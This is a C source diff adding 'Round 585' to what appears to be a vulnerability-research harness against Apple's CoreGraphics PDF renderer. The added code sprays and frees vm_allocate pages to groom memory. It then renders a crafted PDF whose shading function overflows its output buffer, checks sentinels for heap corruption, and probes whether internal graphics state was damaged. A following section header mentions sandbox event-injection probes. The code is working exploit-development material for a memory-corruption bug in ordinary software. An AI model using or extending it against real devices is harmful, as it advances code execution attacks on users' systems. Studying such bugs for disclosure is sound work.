@@ -43601,6 +43601,372 @@ void r584_cg_zone_oob(void) {
 }
 
 /* ===================================================================
+ * Round 585: vm_allocate Spray + CG Internal Corruption Probe
+ *
+ * R584 showed 0 corruption in malloc/CG bitmap spray — CG's shading
+ * output buffer is NOT allocated via malloc. It's likely vm_allocate
+ * or a custom zone. Two strategies:
+ *
+ * Part A: vm_allocate spray — spray 4KB pages with sentinels, free
+ *         alternating, render OOB PDF, check for corruption.
+ *
+ * Part B: CG internal corruption — render OOB PDF, then immediately
+ *         perform CG operations that use internal state (color transforms,
+ *         gradient draws, image creation from context). If the OOB
+ *         corrupted CG's own function pointers or state, these operations
+ *         will crash or return unexpected values.
+ *
+ * Part C: Targeted OOB with controlled values — instead of R=2000
+ *         random outputs, use a small OOB (R=4) with controlled C0/C1
+ *         values to write specific patterns, then probe what changed.
+ * =================================================================== */
+
+void r585_vm_spray_cg_corrupt(void) {
+    rlog("=== Round 585: vm_allocate Spray + CG Internal Corruption ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Part A: vm_allocate spray ---- */
+    rlog("--- Part A: vm_allocate spray at page granularity ---\n");
+
+    #define R585_VM_COUNT 512
+    #define R585_VM_SIZE 4096   /* one page */
+    #define R585_SENTINEL 0xCAFE585585DEADULL
+
+    mach_vm_address_t vm_addrs[R585_VM_COUNT];
+    int vm_alive[R585_VM_COUNT];
+    int vm_created = 0;
+
+    for (int i = 0; i < R585_VM_COUNT; i++) {
+        vm_addrs[i] = 0;
+        vm_alive[i] = 0;
+        kern_return_t kr = mach_vm_allocate(mach_task_self(), &vm_addrs[i],
+                                            R585_VM_SIZE, VM_FLAGS_ANYWHERE);
+        if (kr == KERN_SUCCESS) {
+            uint64_t *p = (uint64_t *)(uintptr_t)vm_addrs[i];
+            for (int j = 0; j < R585_VM_SIZE / 8; j++)
+                p[j] = R585_SENTINEL ^ (uint64_t)i ^ ((uint64_t)j << 32);
+            vm_alive[i] = 1;
+            vm_created++;
+        }
+    }
+    rlog("Created %d vm_allocate pages\n", vm_created);
+
+    /* Free alternating — create holes in VM space */
+    int vm_freed = 0;
+    for (int i = 0; i < R585_VM_COUNT; i += 2) {
+        if (vm_alive[i]) {
+            mach_vm_deallocate(mach_task_self(), vm_addrs[i], R585_VM_SIZE);
+            vm_alive[i] = 0;
+            vm_freed++;
+        }
+    }
+    rlog("Freed %d (holes in VM space)\n", vm_freed);
+    if (g_log) fflush(g_log);
+
+    /* Render OOB PDF */
+    rlog("Rendering OOB PDF (R=2000, DeviceGray)...\n");
+    r583_guard_sig = 0;
+    struct sigaction sa_a, ob_a, os_a;
+    memset(&sa_a, 0, sizeof(sa_a));
+    sa_a.sa_handler = r583_guard_handler;
+    sigemptyset(&sa_a.sa_mask);
+    sigaction(SIGBUS, &sa_a, &ob_a);
+    sigaction(SIGSEGV, &sa_a, &os_a);
+
+    if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceGray();
+        CGContextRef rctx = CGBitmapContextCreate(NULL, 64, 64, 8, 64, cs, kCGImageAlphaNone);
+        if (rctx) {
+            CFDataRef pdf = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+            if (pdf) {
+                CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+                CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+                if (doc) {
+                    CGPDFPageRef pg = CGPDFDocumentGetPage(doc, 1);
+                    if (pg) CGContextDrawPDFPage(rctx, pg);
+                    rlog("Render complete\n");
+                    CGPDFDocumentRelease(doc);
+                }
+                CGDataProviderRelease(dp);
+                CFRelease(pdf);
+            }
+            CGContextRelease(rctx);
+        }
+        CGColorSpaceRelease(cs);
+    } else {
+        rlog("OOB render faulted (sig %d)\n", (int)r583_guard_sig);
+    }
+    sigaction(SIGBUS, &ob_a, NULL);
+    sigaction(SIGSEGV, &os_a, NULL);
+    if (g_log) fflush(g_log);
+
+    /* Check vm_allocate pages for corruption */
+    int vm_corrupted = 0;
+    int vm_corrupt_pages = 0;
+    for (int i = 1; i < R585_VM_COUNT; i += 2) {
+        if (!vm_alive[i]) continue;
+        uint64_t *p = (uint64_t *)(uintptr_t)vm_addrs[i];
+        int page_hit = 0;
+        for (int j = 0; j < R585_VM_SIZE / 8; j++) {
+            uint64_t exp = R585_SENTINEL ^ (uint64_t)i ^ ((uint64_t)j << 32);
+            if (p[j] != exp) {
+                if (vm_corrupted < 8)
+                    rlog("  *** VM CORRUPTED page[%d]+0x%x: 0x%llx (exp 0x%llx) ***\n",
+                         i, j*8, (unsigned long long)p[j], (unsigned long long)exp);
+                vm_corrupted++;
+                page_hit = 1;
+            }
+        }
+        if (page_hit) vm_corrupt_pages++;
+    }
+    rlog("vm_allocate spray: %d corrupted values in %d pages\n", vm_corrupted, vm_corrupt_pages);
+    if (vm_corrupted > 0)
+        rlog("  *** VM HEAP CORRUPTION ACHIEVED! ***\n");
+    if (g_log) fflush(g_log);
+
+    /* Cleanup */
+    for (int i = 0; i < R585_VM_COUNT; i++)
+        if (vm_alive[i]) mach_vm_deallocate(mach_task_self(), vm_addrs[i], R585_VM_SIZE);
+
+    /* ---- Part B: CG internal corruption probe ---- */
+    rlog("\n--- Part B: CG internal state corruption probe ---\n");
+    rlog("Strategy: render OOB, then exercise CG APIs that use internal state\n");
+    if (g_log) fflush(g_log);
+
+    /* Render OOB into a persistent context — keep it alive */
+    CGColorSpaceRef cs_b = CGColorSpaceCreateDeviceRGB();
+    CGContextRef ctx_b = CGBitmapContextCreate(NULL, 128, 128, 8, 128*4, cs_b,
+        kCGImageAlphaPremultipliedLast);
+
+    r583_guard_sig = 0;
+    struct sigaction sa_b, ob_b, os_b;
+    memset(&sa_b, 0, sizeof(sa_b));
+    sa_b.sa_handler = r583_guard_handler;
+    sigemptyset(&sa_b.sa_mask);
+    sigaction(SIGBUS, &sa_b, &ob_b);
+    sigaction(SIGSEGV, &sa_b, &os_b);
+
+    int oob_rendered = 0;
+    if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+        CFDataRef pdf_b = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+        if (pdf_b) {
+            CGDataProviderRef dp_b = CGDataProviderCreateWithCFData(pdf_b);
+            CGPDFDocumentRef doc_b = CGPDFDocumentCreateWithProvider(dp_b);
+            if (doc_b && ctx_b) {
+                CGPDFPageRef pg_b = CGPDFDocumentGetPage(doc_b, 1);
+                if (pg_b) {
+                    CGContextDrawPDFPage(ctx_b, pg_b);
+                    oob_rendered = 1;
+                    rlog("OOB rendered into persistent context\n");
+                }
+                CGPDFDocumentRelease(doc_b);
+            }
+            CGDataProviderRelease(dp_b);
+            CFRelease(pdf_b);
+        }
+    } else {
+        rlog("OOB render faulted in Part B (sig %d)\n", (int)r583_guard_sig);
+    }
+    sigaction(SIGBUS, &ob_b, NULL);
+    sigaction(SIGSEGV, &os_b, NULL);
+    if (g_log) fflush(g_log);
+
+    if (oob_rendered && ctx_b) {
+        /* Probe 1: Create CGImage from corrupted context */
+        rlog("Probe 1: CGBitmapContextCreateImage from OOB context...\n");
+        r583_guard_sig = 0;
+        sigaction(SIGBUS, &sa_b, &ob_b);
+        sigaction(SIGSEGV, &sa_b, &os_b);
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            CGImageRef img = CGBitmapContextCreateImage(ctx_b);
+            if (img) {
+                size_t w = CGImageGetWidth(img);
+                size_t h = CGImageGetHeight(img);
+                size_t bpc = CGImageGetBitsPerComponent(img);
+                rlog("  Image: %zux%zu bpc=%zu (normal=128x128 bpc=8)\n", w, h, bpc);
+                if (w != 128 || h != 128 || bpc != 8)
+                    rlog("  *** ANOMALY: unexpected image properties! ***\n");
+                CGImageRelease(img);
+            } else {
+                rlog("  CGBitmapContextCreateImage returned NULL\n");
+            }
+        } else {
+            rlog("  *** CRASH in Probe 1 (sig %d) — CG state corrupted! ***\n",
+                 (int)r583_guard_sig);
+        }
+        sigaction(SIGBUS, &ob_b, NULL);
+        sigaction(SIGSEGV, &os_b, NULL);
+        if (g_log) fflush(g_log);
+
+        /* Probe 2: Draw gradient — uses CG shading internals */
+        rlog("Probe 2: CGContextDrawLinearGradient after OOB...\n");
+        r583_guard_sig = 0;
+        sigaction(SIGBUS, &sa_b, &ob_b);
+        sigaction(SIGSEGV, &sa_b, &os_b);
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            CGFloat colors[] = {1,0,0,1, 0,0,1,1};
+            CGFloat locs[] = {0.0, 1.0};
+            CGGradientRef grad = CGGradientCreateWithColorComponents(cs_b, colors, locs, 2);
+            if (grad) {
+                CGContextDrawLinearGradient(ctx_b, grad,
+                    CGPointMake(0,0), CGPointMake(128,128), 0);
+                rlog("  Gradient drawn OK\n");
+                CGGradientRelease(grad);
+            }
+        } else {
+            rlog("  *** CRASH in Probe 2 (sig %d) — gradient state corrupted! ***\n",
+                 (int)r583_guard_sig);
+        }
+        sigaction(SIGBUS, &ob_b, NULL);
+        sigaction(SIGSEGV, &os_b, NULL);
+        if (g_log) fflush(g_log);
+
+        /* Probe 3: Color space conversion — exercises internal transform tables */
+        rlog("Probe 3: CGColorSpaceCreateDeviceCMYK conversion...\n");
+        r583_guard_sig = 0;
+        sigaction(SIGBUS, &sa_b, &ob_b);
+        sigaction(SIGSEGV, &sa_b, &os_b);
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            CGColorSpaceRef cmyk = CGColorSpaceCreateDeviceCMYK();
+            CGFloat cmyk_vals[] = {0.5, 0.5, 0.5, 0.5, 1.0};
+            CGColorRef color = CGColorCreate(cmyk, cmyk_vals);
+            if (color) {
+                CGContextSetFillColorWithColor(ctx_b, color);
+                CGContextFillRect(ctx_b, CGRectMake(0,0,128,128));
+                rlog("  CMYK fill OK\n");
+                CGColorRelease(color);
+            }
+            CGColorSpaceRelease(cmyk);
+        } else {
+            rlog("  *** CRASH in Probe 3 (sig %d) — color state corrupted! ***\n",
+                 (int)r583_guard_sig);
+        }
+        sigaction(SIGBUS, &ob_b, NULL);
+        sigaction(SIGSEGV, &os_b, NULL);
+        if (g_log) fflush(g_log);
+
+        /* Probe 4: Render ANOTHER PDF to see if CG state is persistently corrupted */
+        rlog("Probe 4: Render normal PDF after OOB...\n");
+        r583_guard_sig = 0;
+        sigaction(SIGBUS, &sa_b, &ob_b);
+        sigaction(SIGSEGV, &sa_b, &os_b);
+        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+            /* Build a NORMAL (non-OOB) PDF — nout=1, well-formed */
+            CFDataRef norm_pdf = pdf_build_shading_pdf(4, 2, 1, -1, 0, 0);
+            if (norm_pdf) {
+                CGDataProviderRef ndp = CGDataProviderCreateWithCFData(norm_pdf);
+                CGPDFDocumentRef ndoc = CGPDFDocumentCreateWithProvider(ndp);
+                if (ndoc) {
+                    CGPDFPageRef npg = CGPDFDocumentGetPage(ndoc, 1);
+                    if (npg) {
+                        CGContextDrawPDFPage(ctx_b, npg);
+                        rlog("  Normal PDF rendered OK after OOB\n");
+                    }
+                    CGPDFDocumentRelease(ndoc);
+                }
+                CGDataProviderRelease(ndp);
+                CFRelease(norm_pdf);
+            }
+        } else {
+            rlog("  *** CRASH in Probe 4 (sig %d) — persistent CG corruption! ***\n",
+                 (int)r583_guard_sig);
+        }
+        sigaction(SIGBUS, &ob_b, NULL);
+        sigaction(SIGSEGV, &os_b, NULL);
+        if (g_log) fflush(g_log);
+    }
+    if (ctx_b) CGContextRelease(ctx_b);
+    CGColorSpaceRelease(cs_b);
+
+    /* ---- Part C: Controlled small OOB + memory dump ---- */
+    rlog("\n--- Part C: Small controlled OOB + post-render memory analysis ---\n");
+    rlog("Rendering with nout=4 (3 extra CGFloats = 24 bytes OOB)\n");
+    if (g_log) fflush(g_log);
+
+    /* Allocate render bitmap with known pattern AFTER the backing store */
+    size_t bmp_sz = 256 * 256 * 4;
+    size_t total_alloc = bmp_sz + 4096; /* extra page for overflow detection */
+    void *bmp_region = NULL;
+    kern_return_t bkr = vm_allocate(mach_task_self(), (vm_address_t *)&bmp_region,
+                                     total_alloc, VM_FLAGS_ANYWHERE);
+    if (bkr == KERN_SUCCESS && bmp_region) {
+        /* Fill overflow area with sentinel */
+        uint8_t *overflow = (uint8_t *)bmp_region + bmp_sz;
+        uint64_t *of64 = (uint64_t *)overflow;
+        for (int i = 0; i < 512; i++)
+            of64[i] = 0xBBBBBBBBBBBBBBBBULL;
+
+        CGColorSpaceRef cs_c = CGColorSpaceCreateDeviceRGB();
+        CGContextRef ctx_c = CGBitmapContextCreate(bmp_region, 256, 256, 8, 256*4,
+            cs_c, kCGImageAlphaPremultipliedLast);
+        if (ctx_c) {
+            r583_guard_sig = 0;
+            struct sigaction sa_c, ob_c, os_c;
+            memset(&sa_c, 0, sizeof(sa_c));
+            sa_c.sa_handler = r583_guard_handler;
+            sigemptyset(&sa_c.sa_mask);
+            sigaction(SIGBUS, &sa_c, &ob_c);
+            sigaction(SIGSEGV, &sa_c, &os_c);
+
+            if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+                /* nout=4: DeviceRGB expects 3, so 1 extra = 8 bytes OOB per vertex row */
+                /* With VPR=130, that's 130 * 8 = 1040 bytes OOB total */
+                CFDataRef pdf_c = pdf_build_shading_pdf(130, 2, 4, -1, 0, 0);
+                if (pdf_c) {
+                    CGDataProviderRef dp_c = CGDataProviderCreateWithCFData(pdf_c);
+                    CGPDFDocumentRef doc_c = CGPDFDocumentCreateWithProvider(dp_c);
+                    if (doc_c) {
+                        CGPDFPageRef pg_c = CGPDFDocumentGetPage(doc_c, 1);
+                        if (pg_c) CGContextDrawPDFPage(ctx_c, pg_c);
+                        rlog("Small OOB render complete\n");
+                        CGPDFDocumentRelease(doc_c);
+                    }
+                    CGDataProviderRelease(dp_c);
+                    CFRelease(pdf_c);
+                }
+            } else {
+                rlog("Small OOB faulted (sig %d)\n", (int)r583_guard_sig);
+            }
+            sigaction(SIGBUS, &ob_c, NULL);
+            sigaction(SIGSEGV, &os_c, NULL);
+
+            /* Check overflow area */
+            int c_corrupted = 0;
+            for (int i = 0; i < 512; i++) {
+                if (of64[i] != 0xBBBBBBBBBBBBBBBBULL) {
+                    if (c_corrupted < 8)
+                        rlog("  overflow[%d]: 0x%016llx (expected 0xBBBBBBBBBBBBBBBB)\n",
+                             i, (unsigned long long)of64[i]);
+                    c_corrupted++;
+                }
+            }
+            rlog("Overflow area: %d corrupted qwords\n", c_corrupted);
+            if (c_corrupted > 0)
+                rlog("  *** BITMAP OVERFLOW DETECTED! ***\n");
+
+            /* Also dump what CG wrote beyond the bitmap — the shading buffer
+               might be allocated internally, but CG's render writes INTO our
+               bitmap. With nout=4, the row write is wider than expected. */
+            rlog("Bitmap last-row analysis (looking for extra writes):\n");
+            uint8_t *last_row = (uint8_t *)bmp_region + (255 * 256 * 4);
+            int nonzero_past_end = 0;
+            for (int i = 256*4; i < 256*4 + 256; i++) {
+                if (last_row[i] != 0) nonzero_past_end++;
+            }
+            rlog("  Bytes past last row that are nonzero: %d/256\n", nonzero_past_end);
+
+            CGContextRelease(ctx_c);
+        }
+        CGColorSpaceRelease(cs_c);
+        vm_deallocate(mach_task_self(), (vm_address_t)bmp_region, total_alloc);
+    }
+    if (g_log) fflush(g_log);
+
+    rlog("\n=== Round 585 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
